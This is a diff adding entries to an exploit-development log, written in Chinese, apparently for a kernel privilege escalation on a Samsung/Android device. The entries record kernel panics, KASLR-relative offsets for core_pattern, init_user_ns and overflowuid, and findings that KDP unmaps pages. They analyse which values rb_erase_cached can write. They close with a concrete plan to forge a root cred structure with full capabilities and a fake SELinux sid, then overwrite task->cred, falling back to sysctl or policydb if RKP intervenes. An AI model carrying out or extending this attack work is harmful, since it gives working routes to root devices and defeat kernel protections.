@@ -3226,3 +3226,50 @@ lr : adjust_prio_chain+0x330 ; x0 = node = base+0x3ce0 ✓ ; x1 = lk+0x10 ✓
    ⇒ policydb 在 kmalloc 堆（不受 KDP/RKP 保护）⇒ 但需要先有"读"来定位
 两者都需要 **先有读原语**（或至少一个可定位的堆对象），这正是下一步。
 ```
+
+## A230–A233（round 1051）
+
+### A230 `G12_TASK_SB` 必须在 run_stage 内应用（main 里 g_stack_base 还是 0）
+```
+KP1636: try_to_wake_up+0x4c  故障地址 0x28c8 = 0x2000 + 0x8c8
+⇒ fake task 被算成字面 0x2000（main 里 g_stack_base==0）
+已修：run_stage 内在栈泄漏之后 `if (G12_TASK_SB) g_task = g_stack_base + off;`
+```
+
+### A231 ★ slide 每次 boot 都变 —— 目标地址**必须**用 REL
+```
+同一 pc=0xffffff800ac70230（core_pattern-8）：
+   boot A: 链走到 [9]（写成功、页面映射）
+   boot B(KP1637): 读 parent->rb_left = 0xffffff800ac70240 直接 paging request
+⇒ 绝对地址只在 slide=0 的 boot 有效；g_text 已含 slide ⇒ 一律用 G12_R*_PC_REL / *_RIGHT_REL
+   （core_pattern 的 off = 0x2bf0238；init_user_ns = 0x2bbc800；overflowuid = 0x2bbcd00）
+```
+
+### A232 init_user_ns 页是 **KDP unmapped**（不是 slide 造成的）
+```
+KP1635 的那次 boot：oLoop.txt 实测 "kaslr slide=0x0 text=0xffffff8008080000 score=26140/14563"
+但读 init_user_ns+8 (0xffffff800ac3c808) 仍 paging request ⇒ **KDP 把该页从 EL1 摘除**
+⇒ "两次零写 init_user_ns+overflowuid ⇒ getuid()=0" 路线确认不可行
+```
+
+### A233 ★ rb_erase_cached 三条路径的写点全是"指针值"
+```
+!tmp 分支 : +0x180 str x9,[parent,#8]      ; parent->rb_right = child(node指针)
+            +0x188 str x10,[child]         ; child->__rb_parent_color = pc
+!child 分支: +0xb8 str x12,[child_left]    ; 值 = pc|child
+            +0xd4 str x9,[parent,#8]       ; parent->rb_right = child
+            +0xf0 str x11,[child]          ; child->__rb_parent_color = pc
+⇒ **能写的只有 0 或内核指针**（node/child/pc）——写不了 ASCII
+   ⇒ core_pattern/modprobe_path 这类"字符串"目标不可行；
+   ⇒ 可行的是**指针字段**：task->cred / sysctl .data / fops 指针 / 页表
+```
+
+### 下一轮（明确两步）
+```
+① 先拿"干净写"：G12_R1_PC_REL=0x2bf0230（core_pattern-8）+ FLOCK_SB=0x100 + TASK_SB=0x2000
+   ⇒ 若设备存活 ⇒ 受控写可重复，里程碑达成
+② 再打**假 cred**：在 MCAST 内核栈缓冲里构造 cred{usage=大, uid=euid=fsuid=0, caps=全1,
+   security→假 task_security_struct{sid=1}}，然后一次写 `*(task->cred) = 该缓冲地址`
+   （值是栈地址 ⇒ 形状(a) 的附带写落在我们自己的缓冲里，安全）
+   ⇒ getuid()==0 即判据 B；若 RKP 拦截，退回 sysctl .data → 读窗口 → policydb 路线
+```
